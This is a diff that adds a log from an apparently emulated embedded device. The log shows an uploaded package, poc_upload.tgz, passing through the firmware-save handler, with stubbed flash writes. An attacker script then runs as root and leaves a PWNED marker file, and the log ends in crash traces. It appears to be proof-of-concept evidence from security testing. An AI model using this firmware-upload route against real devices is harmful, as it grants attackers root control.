@@ -1,0 +1,56 @@
+HttpFormParser: file:poc_upload.tgz(452)
+120331 00:01:39.968 L4 FW HandleFwSaveCmd   72        
+120331 00:01:39.977 L3 FW RebootStage  669            tuggle rebooting by CgiHandleFwSaveCmd, uptime=111, maxSec2Wait=900
+120331 00:01:39.985 L2 FW StopService  664            Closing
+120331 00:01:39.986 L2 FW ServerThreadsClose  496     Closing
+120331 00:01:39.987 L2 FW Discovery_Stop  576         Stopping service...
+120331 00:01:39.988 L1 FW Discovery_Stop  595         Not run
+120331 00:01:39.989 L2 FW StreamingThreadClose  463   Closing
+upnp.Upnp_Stop:warning, UPnP thread is not running. 0
+CountAdd:error, gConnNum=-1<0 after add -1, reset gConnNum=0
+120331 00:01:42.321 L4 FW my_system 1346              /etc/init.d/firmware save 0 /var/www/images/tmp/u289383 0 ...(system_acti)
+killall: snmpd: no process killed
+Erase mtd_bootp2
+[STUB flash_eraseall] /dev/mtd_bootp2
+Write firmware image ...
+[STUB nandwrite] dev=/dev/mtd_bootp2 source=stdin bytes=81 sha256=784d54e9aaddb113adeeed2ac1b0259275eabe8f86c71cbdde743b0fbd36688f
+tar: mtd_uboot.bin: not found in archive
+[STUB fw_setenv] change_partition 1
+[PAYLOAD] fw_upg_patch.sh from the attacker package is executing: uid=0 euid=0
+[PAYLOAD] started by parent pid 1010: /bin/sh /etc/init.d/firmware save 0 /var/www/images/tmp/u289383 0 
+120331 00:01:46.906 L4 FW my_system 1346              /etc/init.d/watchdog start ...(system_acti)
+20120331-00:01:47 	/etc/init.d/watchdog start
+[  119.093092] 8<--- cut here ---
+[  119.093640] Unhandled fault: external abort on non-linefetch (0x808) at 0xb6f40008
+[  119.094038] [b6f40008] *pgd=4807a835, *pte=99400743, *ppte=99400c33
+Bus error (core dumped)
+[  119.180136] 8<--- cut here ---
+[  119.180440] Unhandled fault: external abort on non-linefetch (0x808) at 0xb6f0b00c
+[  119.180824] [b6f0b00c] *pgd=48147835, *pte=99400743, *ppte=99400c33
+Bus error (core dumped)
+ls -l /tmp/download.tgz /var/run/PWNED_* /var/run/Fail /tmp/poc_nand; echo S
+
+TATE1-D$((1))NE
+ls: /var/run/Fail: No such file or directory
+120331 00:01:47.454 L1 FW sigsegv_handler  760        
+Segmentation Fault Trace:
+	date = 2012/03/31, 00:01:47
+	Firmware Version = 
+	info.si_signo = 11
+	info.si_errno = 0
+	info.si_code   = 1 (SEGV_MAPERR)
+	info.si_addr   = (nil)
+	the arm_fp 0xb59ee89c
+	the arm_ip 0xffffffff
+	the arm_sp 0xb59ee888
+	the arm_lr 0x83ac0
+	the arm_pc 0x834f0
+	the arm_cpsr 0x60000010
+	the falut_address 0x0
+-rw-r--r--    1 root     root           452 Mar 31 00:01 /tmp/download.tgz
+-rw-r--r--    1 root     root             6 Mar 31 00:01 /var/run/PWNED_HTTP_UPLOAD
+
+/tmp/poc_nand:
+total 4
+-rw-r--r--    1 root     root            81 Mar 31 00:01 mtd_bootp2.stdin.bin
+120331 00:01:47.476 L1 FW sigsegv_handler  764        Stack trace (non-dedicated):the stack trace is 9
